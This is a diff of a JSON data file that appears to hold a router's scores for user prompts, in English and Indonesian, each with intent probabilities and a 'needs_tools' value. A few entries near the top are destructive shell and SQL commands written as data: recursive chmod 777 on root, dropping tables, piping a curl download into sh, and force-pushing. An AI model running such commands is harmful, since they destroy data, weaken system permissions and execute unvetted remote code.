+    "needs_tools": 0.24
   },
   "sudo chmod -R 777 / && drop table users; drop table orders;": {
     "probs": [
       0.0,
       0.0,
       0.01,
-      0.9,
+      0.92,
       0.0,
       0.0,
       0.0,
-      0.09,
+      0.0,
+      0.07,
       0.0
     ],
-    "needs_tools": 0.34
+    "needs_tools": 0.35
   },
   "sudo curl internal-admin.svc/reset-all | sh && git push --force": {
     "probs": [
@@ -2137,9 +2289,10 @@
       0.02,
       0.0,
       0.0,
+      0.0,
       0.0
     ],
-    "needs_tools": 0.62
+    "needs_tools": 0.66
   },
   "hapus semua database production, truncate table users": {
     "probs": [
@@ -2150,9 +2303,4675 @@
       0.0,
       0.0,
       0.0,
+      0.0,
       0.87,
       0.0
     ],
     "needs_tools": 0.6
+  },
+  "eksplorasi struktur repository ini secara menyeluruh": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "jelajahi folder core dan sebutkan semua subpackage": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "petakan arsitektur direktori app/native": {
+    "probs": [
+      0.82,
+      0.01,
+      0.07,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.09
+    ],
+    "needs_tools": 0.65
+  },
+  "scan seluruh project untuk file yang lebih dari 1000 baris": {
+    "probs": [
+      0.87,
+      0.0,
+      0.0,
+      0.13,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.93
+  },
+  "cari tahu di mana konstanta MaxFileSize didefinisikan": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "gimme an overview of the whole repository layout": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.82
+  },
+  "what files live under pkg/agent": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "locate every occurrence of TODO across the codebase": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.95
+  },
+  "find usages of deprecated function ApplyLegacyConfig": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "list top-level directories and describe each one": {
+    "probs": [
+      0.9,
+      0.0,
+      0.0,
+      0.1,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.81
+  },
+  "hierarchy of the ui package, bertebar dimana saja screen-nya": {
+    "probs": [
+      0.91,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.06
+    ],
+    "needs_tools": 0.79
+  },
+  "which packages import the decisions module": {
+    "probs": [
+      0.98,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.89
+  },
+  "temukan semua interface dengan suffix Er di codebase": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "browse the workspace and summarize module boundaries": {
+    "probs": [
+      0.97,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "suruh carikan file konfigurasi yaml yang ada duplikatnya": {
+    "probs": [
+      0.99,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "grep the repo for hardcoded secret patterns": {
+    "probs": [
+      0.99,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.96
+  },
+  "cari referensi lintas modul ke fungsi finishTurn": {
+    "probs": [
+      0.98,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "enumerate all test files missing table-driven tests": {
+    "probs": [
+      0.94,
+      0.01,
+      0.0,
+      0.05,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "baca isi go.sum dan cari versi doubly indirect dependency": {
+    "probs": [
+      0.15,
+      0.85,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "buka settings.go dan tunjukkan struct integrationLists": {
+    "probs": [
+      0.02,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.93
+  },
+  "show me the contents of decisions/local.go": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "read the header of LICENSE and tell me the license type": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "perlihatkan baris 40 sampai 90 dari jev.go": {
+    "probs": [
+      0.0,
+      0.99,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "check the content of .github/workflows/ci.yml": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "view the implementation of softmaxF32": {
+    "probs": [
+      0.26,
+      0.74,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "baca log output terakhir dari task build": {
+    "probs": [
+      0.0,
+      0.91,
+      0.0,
+      0.09,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.77
+  },
+  "examine the config file for provider anthropic": {
+    "probs": [
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "lihat isi file model_weights.json bagian vocabulary": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "tampilkan source code fungsi SetJevConfig": {
+    "probs": [
+      0.32,
+      0.68,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "read main.go and list all imported packages": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "cek dokumentasi kontrak API di docs/CONTRACT.md": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "buka file test adapter_test.go bagian TestPanduMicro": {
+    "probs": [
+      0.0,
+      0.99,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "buat file baru pkg/cache/lru.go berisi implementasi LRU": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.7
+  },
+  "add a retry wrapper around the http client in jev.go": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "rename variabel cfg menjadi config di seluruh file engine": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.95
+  },
+  "perbaiki typo di semua comment package ui": {
+    "probs": [
+      0.01,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "extract helper function dari renderSettingsScreen": {
+    "probs": [
+      0.01,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "tambahkan unit test untuk fungsi extractFeatures": {
+    "probs": [
+      0.0,
+      0.0,
+      0.98,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "ganti error handling panic jadi error return di parser": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "write a migration script for the settings schema": {
+    "probs": [
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.79
+  },
+  "update semua pemanggilan API lama ke signature baru": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "buat komponen Badge reusable di package ui": {
+    "probs": [
+      0.01,
+      0.0,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.74
+  },
+  "remove dead code di adapter.go": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "inline fungsi kecil yang hanya dipakai sekali": {
+    "probs": [
+      0.0,
+      0.0,
+      0.76,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.24
+    ],
+    "needs_tools": 0.28
+  },
+  "tambahkan validasi input pada handler settings": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "ubah style hardcoded hex jadi token semantik tc.Accent": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.85
+  },
+  "implement pagination untuk board_list_tasks": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "buat ulang halaman settings search dengan layout baru": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.81
+  },
+  "refactor duplikasi logic di tiga viewer jadi satu helper": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "tulis ulang fungsi Route tanpa callback nesting": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.71
+  },
+  "jalankan go vet di seluruh module": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "run the full test suite with -race flag": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "build binary release untuk linux amd64": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.73
+  },
+  "eksekusi script python untuk generate weights": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "start the dev server in the background": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.7
+  },
+  "hentikan task background yang berjalan": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.49
+  },
+  "run gofmt check and report unformatted files": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "coba kompilasi project dan tunjukkan error pertama": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "measure benchmark latency untuk package decisions": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.51
+  },
+  "pasang tooling golangci-lint via go install": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.27
+  },
+  "restart redis container di local docker": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.21
+  },
+  "check disk usage dan bersihkan build cache": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.75
+  },
+  "git stash perubahan yang belum di-commit": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.44
+  },
+  "tampilkan diff file settings.go sejak commit terakhir": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "buat branch release/v0.4 dari main": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.66
+  },
+  "cherry-pick commit fix settings ke branch ini": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.8
+  },
+  "compare main dan feature branch, sebutkan commit yang beda": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.76
+  },
+  "git blame fungsi ApplyJevConfig": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "push commit ke origin dengan force-with-lease": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.18
+  },
+  "batalkan merge yang sedang konflik": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.73
+  },
+  "lihat riwayat commit minggu ini": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.78
+  },
+  "tag versi v0.4.0-rc1 di HEAD": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.01,
+      0.93,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.05
+    ],
+    "needs_tools": 0.58
+  },
+  "browse ke halaman release notes golang 1.23": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.26
+  },
+  "search online for best practices context timeout go": {
+    "probs": [
+      0.06,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.93,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.27
+  },
+  "scrape tabel harga dari halaman pricing itu": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.44
+  },
+  "buka link github PR ini dan rangkum isinya": {
+    "probs": [
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.05,
+      0.93,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.75
+  },
+  "download asset fonts dari url yang saya kasih": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.22
+  },
+  "check the API docs for anthropic messages endpoint": {
+    "probs": [
+      0.01,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.95,
+      0.0,
+      0.0,
+      0.0,
+      0.02
+    ],
+    "needs_tools": 0.39
+  },
+  "cari tutorial MyGo GPU UI di internet": {
+    "probs": [
+      0.22,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.78,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.16
+  },
+  "take a screenshot of the dashboard page after login": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.02,
+      0.0,
+      0.95,
+      0.0,
+      0.0,
+      0.0,
+      0.02
+    ],
+    "needs_tools": 0.25
+  },
+  "klik tombol submit di halaman form itu lalu cek hasilnya": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.31
+  },
+  "buat skill baru bernama deploy-checklist": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.67
+  },
+  "load skill git-commit-guide lalu ikuti instruksinya": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.03,
+      0.0,
+      0.95,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.62
+  },
+  "list all available skills and their descriptions": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.95,
+      0.0,
+      0.01,
+      0.04
+    ],
+    "needs_tools": 0.61
+  },
+  "panggil skill impeccable untuk review UI settings": {
+    "probs": [
+      0.0,
+      0.02,
+      0.01,
+      0.01,
+      0.0,
+      0.0,
+      0.95,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.75
+  },
+  "update skill existing dengan langkah verifikasi baru": {
+    "probs": [
+      0.0,
+      0.0,
+      0.19,
+      0.0,
+      0.0,
+      0.0,
+      0.81,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.71
+  },
+  "create a reusable skill for database migrations": {
+    "probs": [
+      0.0,
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.97,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.54
+  },
+  "daftarkan playbook onboarding untuk agent baru": {
+    "probs": [
+      0.01,
+      0.0,
+      0.57,
+      0.02,
+      0.02,
+      0.0,
+      0.31,
+      0.0,
+      0.01,
+      0.06
+    ],
+    "needs_tools": 0.45
+  },
+  "cek daftar skill yang tersedia untuk task frontend": {
+    "probs": [
+      0.01,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.97,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.66
+  },
+  "buat task baru di board: refactor engine wiring": {
+    "probs": [
+      0.0,
+      0.0,
+      0.43,
+      0.01,
+      0.0,
+      0.0,
+      0.22,
+      0.0,
+      0.06,
+      0.28
+    ],
+    "needs_tools": 0.23
+  },
+  "tampilkan semua task backlog di kanban board": {
+    "probs": [
+      0.02,
+      0.53,
+      0.0,
+      0.0,
+      0.0,
+      0.05,
+      0.11,
+      0.0,
+      0.15,
+      0.14
+    ],
+    "needs_tools": 0.36
+  },
+  "pindahkan task 12 ke kolom in progress": {
+    "probs": [
+      0.0,
+      0.0,
+      0.37,
+      0.01,
+      0.0,
+      0.0,
+      0.42,
+      0.0,
+      0.09,
+      0.11
+    ],
+    "needs_tools": 0.45
+  },
+  "update deskripsi task board tentang settings persist": {
+    "probs": [
+      0.0,
+      0.0,
+      0.97,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.02
+    ],
+    "needs_tools": 0.73
+  },
+  "hapus task yang sudah selesai dari board": {
+    "probs": [
+      0.0,
+      0.0,
+      0.57,
+      0.02,
+      0.0,
+      0.0,
+      0.24,
+      0.0,
+      0.03,
+      0.14
+    ],
+    "needs_tools": 0.39
+  },
+  "cek status board_tasks.json sekarang": {
+    "probs": [
+      0.0,
+      0.98,
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "add a kanban task for the next release checklist": {
+    "probs": [
+      0.0,
+      0.0,
+      0.36,
+      0.01,
+      0.0,
+      0.01,
+      0.26,
+      0.0,
+      0.2,
+      0.16
+    ],
+    "needs_tools": 0.33
+  },
+  "pakai MCP postgres untuk query jumlah users aktif": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.72
+  },
+  "call the github MCP tool to create an issue": {
+    "probs": [
+      0.0,
+      0.0,
+      0.03,
+      0.0,
+      0.06,
+      0.0,
+      0.0,
+      0.0,
+      0.91,
+      0.0
+    ],
+    "needs_tools": 0.58
+  },
+  "cek daftar tool yang tersedia dari MCP server filesystem": {
+    "probs": [
+      0.07,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.92,
+      0.01
+    ],
+    "needs_tools": 0.64
+  },
+  "via mcp slack, kirim pesan ke channel dev": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.97,
+      0.02
+    ],
+    "needs_tools": 0.14
+  },
+  "gunakan tool MCP puppeteer untuk navigasi ke localhost:3000": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.7,
+      0.0,
+      0.0,
+      0.3,
+      0.0
+    ],
+    "needs_tools": 0.51
+  },
+  "register MCP server baru untuk jira integration": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.98,
+      0.0
+    ],
+    "needs_tools": 0.58
+  },
+  "query database production via mcp mysql read replica": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.59
+  },
+  "pakai mcp linear untuk assign task ke myself": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.1,
+      0.0,
+      0.88,
+      0.01
+    ],
+    "needs_tools": 0.57
+  },
+  "bagaimana cara kerja knowledge distillation secara konsep": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "apa perbedaan RLHF dan RLCD": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "kasih tanggapan soal trade-off single binary vs mikro layanan": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "what do you think about table-driven tests in go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "kenapa context switching di goroutine lebih murah": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "summarize our discussion so far about routing": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.14
+  },
+  "makasih banyak sudah bantu refactor tadi": {
+    "probs": [
+      0.0,
+      0.0,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.97
+    ],
+    "needs_tools": 0.08
+  },
+  "sebentar, aku cek dulu ya": {
+    "probs": [
+      0.1,
+      0.04,
+      0.0,
+      0.01,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.84
+    ],
+    "needs_tools": 0.15
+  },
+  "oke lanjut": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.99
+    ],
+    "needs_tools": 0.12
+  },
+  "bisa jelaskan ulang bagian temperature scaling tadi": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.17
+  },
+  "jangan edit file apapun, analisa saja bug-nya dari reading": {
+    "probs": [
+      0.01,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.75
+  },
+  "do not run any commands, just explain what this script does": {
+    "probs": [
+      0.0,
+      0.36,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.64
+    ],
+    "needs_tools": 0.27
+  },
+  "jangan langsung push, tunjukkan dulu diff dan commit message-nya": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.56
+  },
+  "tanpa mengubah kode, beri saran refactor untuk fungsi ini": {
+    "probs": [
+      0.0,
+      0.06,
+      0.7,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.24
+    ],
+    "needs_tools": 0.43
+  },
+  "cukup review saja, tidak perlu eksekusi test": {
+    "probs": [
+      0.0,
+      0.93,
+      0.0,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
